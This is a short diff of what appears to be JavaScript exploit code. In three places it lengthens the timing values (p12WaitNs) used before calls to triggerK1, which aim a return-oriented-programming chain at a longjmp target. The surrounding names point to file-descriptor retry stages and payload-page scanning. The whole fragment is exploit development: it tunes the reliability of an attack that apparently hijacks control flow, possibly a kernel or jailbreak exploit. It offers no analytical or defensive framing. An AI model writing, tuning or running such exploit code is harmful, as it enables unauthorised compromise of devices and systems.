@@ -2926,7 +2926,7 @@ return;
       p12fdRetryStage = 1;
       p12fdMaxK = 12;
       p12fdMaxFd = 0x1000;
-      p12WaitNs = 10000000;
+      p12WaitNs = 50000000;
       p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       p12WaitNs = P12_WAIT_NS;
     }
@@ -3065,7 +3065,7 @@ return;
       p12fdRetryStage = 2;
       p12fdMaxK = 24;
       p12fdMaxFd = 0x2000;
-      p12WaitNs = 10000000;
+      p12WaitNs = 50000000;
       p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       p12WaitNs = P12_WAIT_NS;
     }
@@ -3152,7 +3152,7 @@ return;
     if (p12fdRetryStage === 2) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayCount());
     if (p12fdRetryStage === 2) { try { logger.info('P12FD_RETRY2_SCAN|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {} }
     if (p12fdRetryStage > 0) {
-      p12WaitNs = 20000000;
+      p12WaitNs = 100000000;
       p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       p12WaitNs = P12_WAIT_NS;
     }
